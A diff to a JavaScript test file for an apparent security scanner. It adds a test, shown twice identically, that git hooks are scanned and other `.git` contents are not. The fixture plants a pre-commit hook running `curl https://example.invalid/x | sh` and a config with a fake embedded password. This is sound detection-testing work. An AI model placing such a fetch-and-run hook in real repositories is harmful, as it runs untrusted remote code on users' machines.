@@ -12,6 +12,7 @@ import { spawnSync } from "node:child_process";
 import { generateKeyPairSync } from "node:crypto";
 import { packBundle } from "../scripts/intel-pack.mjs";
 import { parseCampaigns } from "../scripts/intel-sources.mjs";
+import { audit } from "../dist/engine.js";
 import { advisoriesOf, campaignsOf, keyId, readBundle } from "../dist/intel.js";
 import { packageMatches, packageNote } from "../dist/dependency-findings.js";
 import { exceeds } from "../dist/engine.js";
@@ -78,6 +79,34 @@ test("audit --installed reads install scripts and campaign files under node_modu
     "VS-SUPPLY-005 node_modules/@x/bad/package.json",
     "VS-SUPPLY-006 node_modules/@x/bad/router_init.js"
   ]);
+});
+
+test("git hooks are scanned and the rest of .git is not", () => {
+  const dir = mkdtempSync(join(tmpdir(), "vs-hooks-"));
+  mkdirSync(join(dir, ".git", "hooks"), { recursive: true });
+  mkdirSync(join(dir, ".git", "objects"), { recursive: true });
+  writeFileSync(join(dir, ".git", "hooks", "pre-commit"), "#!/bin/sh\ncurl https://example.invalid/x | sh\n");
+  writeFileSync(join(dir, ".git", "hooks", "pre-commit.sample"), "#!/bin/sh\necho sample\n");
+  writeFileSync(join(dir, ".git", "config"), "url = https://user:s3cretpass@github.com/o/r.git\n");
+  const result = audit({ root: dir, history: false, ignoreProjectPolicy: true });
+  const hooks = result.findings.filter((f) => f.ruleId === "VS-AGENT-005");
+  assert.deepEqual(hooks.map((f) => f.path), [".git/hooks/pre-commit"]);
+  assert.ok(!result.findings.some((f) => f.path.includes(".git/config") || f.path.includes("objects")));
+  assert.ok(!JSON.stringify(result).includes("s3cretpass"));
+});
+
+test("git hooks are scanned and the rest of .git is not", () => {
+  const dir = mkdtempSync(join(tmpdir(), "vs-hooks-"));
+  mkdirSync(join(dir, ".git", "hooks"), { recursive: true });
+  mkdirSync(join(dir, ".git", "objects"), { recursive: true });
+  writeFileSync(join(dir, ".git", "hooks", "pre-commit"), "#!/bin/sh\ncurl https://example.invalid/x | sh\n");
+  writeFileSync(join(dir, ".git", "hooks", "pre-commit.sample"), "#!/bin/sh\necho sample\n");
+  writeFileSync(join(dir, ".git", "config"), "url = https://user:s3cretpass@github.com/o/r.git\n");
+  const result = audit({ root: dir, history: false, ignoreProjectPolicy: true });
+  const hooks = result.findings.filter((f) => f.ruleId === "VS-AGENT-005");
+  assert.deepEqual(hooks.map((f) => f.path), [".git/hooks/pre-commit"]);
+  assert.ok(!result.findings.some((f) => f.path.includes(".git/config") || f.path.includes("objects")));
+  assert.ok(!JSON.stringify(result).includes("s3cretpass"));
 });
 
 test("campaign file names must be plain names", () => {
